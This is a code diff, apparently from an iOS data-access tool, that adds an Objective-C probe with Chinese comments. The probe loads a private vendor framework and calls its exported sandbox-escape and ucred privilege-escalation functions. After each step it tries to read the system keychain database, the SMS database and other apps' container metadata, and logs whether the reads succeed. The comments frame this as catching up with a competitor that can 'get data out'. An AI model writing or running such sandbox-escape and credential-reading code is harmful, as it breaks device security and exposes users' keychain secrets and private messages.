@@ -1882,6 +1882,116 @@ static int sbx_worse_query(void)
     return 0;
 }
 
+// ===========================================================================
+//  厂商自己的沙盒逃逸（libuiopsersvc 导出）
+//
+//  隔壁 27.2.1 能出数据，而我们的 worse_query / sbx_grant_path 全是 EPERM。
+//  他们包里真正干这活的是 _sbx_escape：
+//      "using ext-table sandbox escape (iOS16-style)"
+//      "com.apple.app-sandbox.read-write" / "com.apple.sandbox.container"
+//      "iOS16 sandbox escape verification failed / succeeded"
+//      "ios16-style escape failed (%d), falling back to patchchain"
+//  _sbx_elevate 则是 ucred 提权（"launchd ucred: 0x%llx" / "elevate success!"）。
+//  这两个我们从来没调用过。这里按「先基线 → 再 escape → 再复测」的顺序跑，
+//  每一步都进 kprobe，设备就算中途挂了也能在后台看到走到哪一步。
+// ===========================================================================
+static int vesc_listing(void)
+{
+    NSArray *a = [[NSFileManager defaultManager]
+                  contentsOfDirectoryAtPath:@"/var/mobile/Containers/Data/Application"
+                  error:NULL];
+    return a ? (int)a.count : -1;
+}
+
+static void vesc_try_read(NSString *label, NSString *path, int stage_tag)
+{
+    int fd = open(path.fileSystemRepresentation, O_RDONLY);
+    int e = errno;
+    char buf[16];
+    ssize_t got = -1;
+    if (fd >= 0) { got = read(fd, buf, sizeof buf); e = errno; close(fd); }
+    sbx_log(@"vesc[%d]: %@ open=%d errno=%d read=%ld",
+            stage_tag, label, fd, fd >= 0 ? 0 : e, (long)got);
+    kprobe_add(13, fd >= 0 && got > 0, (uint64_t)stage_tag,
+               (uint64_t)(fd >= 0 ? 0 : e), (uint64_t)got, "read-%@", label.UTF8String);
+}
+
+int sbx_vendor_escape_probe(void)
+{
+    NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
+                    stringByAppendingPathComponent:@"libuiopsersvc.framework/libuiopsersvc"];
+    void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
+    sbx_log(@"vesc: lib=%p", h);
+    if (!h) { kprobe_add(13, 0, 900, 0, 0, "lib-missing"); return -1; }
+
+    int (*esc)(void *)   = (int (*)(void *))dlsym(h, "sbx_escape");
+    int (*elev)(void)    = (int (*)(void))dlsym(h, "sbx_elevate");
+    int (*wqrun)(void)   = (int (*)(void))dlsym(h, "worse_query_run");
+    int (*wqready)(void) = (int (*)(void))dlsym(h, "worse_query_is_ready");
+    sbx_log(@"vesc: esc=%p elev=%p run=%p ready=%p",
+            (void *)esc, (void *)elev, (void *)wqrun, (void *)wqready);
+    kprobe_add(13, 1, 901, (uint64_t)!!esc, (uint64_t)!!elev, "symbols");
+
+    // ---- 基线：逃逸前到底能不能读 ----
+    int base = vesc_listing();
+    sbx_log(@"vesc: baseline listing=%d", base);
+    kprobe_add(13, base > 0, 902, (uint64_t)base, 0, "baseline-listing");
+    vesc_try_read(@"keychain-2.db", @"/private/var/Keychains/keychain-2.db", 1);
+    vesc_try_read(@"SMS/sms.db", @"/var/mobile/Library/SMS/sms.db", 2);
+
+    // ---- worse_query 就绪（必须在主线程）----
+    if (wqrun && wqready) {
+        int rdy = wqready();
+        sbx_log(@"vesc: ready0=%d", rdy);
+        if (!rdy) {
+            int r = wqrun();
+            sbx_log(@"vesc: wq_run -> %d ready=%d", r, wqready());
+            kprobe_add(13, 1, 903, (uint64_t)r, (uint64_t)wqready(), "wq-run");
+        }
+    }
+
+    // ---- 厂商沙盒逃逸 ----
+    uid_t uid0 = getuid();
+    if (esc) {
+        int r = esc(NULL);
+        sbx_log(@"vesc: sbx_escape(NULL) -> %d", r);
+        kprobe_add(13, r != 0, 904, (uint64_t)(int64_t)r, (uint64_t)uid0, "sbx-escape");
+    } else {
+        kprobe_add(13, 0, 904, 0, 0, "no-sbx-escape");
+    }
+
+    // ---- 复测 ----
+    int after1 = vesc_listing();
+    sbx_log(@"vesc: after escape listing=%d", after1);
+    kprobe_add(13, after1 > 0, 905, (uint64_t)after1, 0, "after-escape-listing");
+    vesc_try_read(@"keychain-2.db", @"/private/var/Keychains/keychain-2.db", 3);
+
+    // 列一个真实容器名，再读它的 metadata
+    NSArray *dirs = [[NSFileManager defaultManager]
+                     contentsOfDirectoryAtPath:@"/var/mobile/Containers/Data/Application"
+                     error:NULL];
+    if (dirs.count > 0) {
+        NSString *first = [@"/var/mobile/Containers/Data/Application"
+                           stringByAppendingPathComponent:dirs.firstObject];
+        vesc_try_read(@"container-metadata",
+                      [first stringByAppendingPathComponent:
+                       @".com.apple.mobile_container_manager.metadata.plist"], 4);
+    }
+
+    // ---- 厂商提权 ----
+    if (elev) {
+        int r = elev();
+        uid_t uid1 = getuid();
+        sbx_log(@"vesc: sbx_elevate -> %d uid %d -> %d", r, uid0, uid1);
+        kprobe_add(13, uid1 == 0, 906, (uint64_t)(int64_t)r, (uint64_t)uid1, "sbx-elevate");
+        vesc_try_read(@"keychain-2.db", @"/private/var/Keychains/keychain-2.db", 5);
+    } else {
+        kprobe_add(13, 0, 906, 0, 0, "no-sbx-elevate");
+    }
+
+    return after1;
+}
+
 int sandbox_bridge_run(void)
 {
     NSFileManager *fm = [NSFileManager defaultManager];
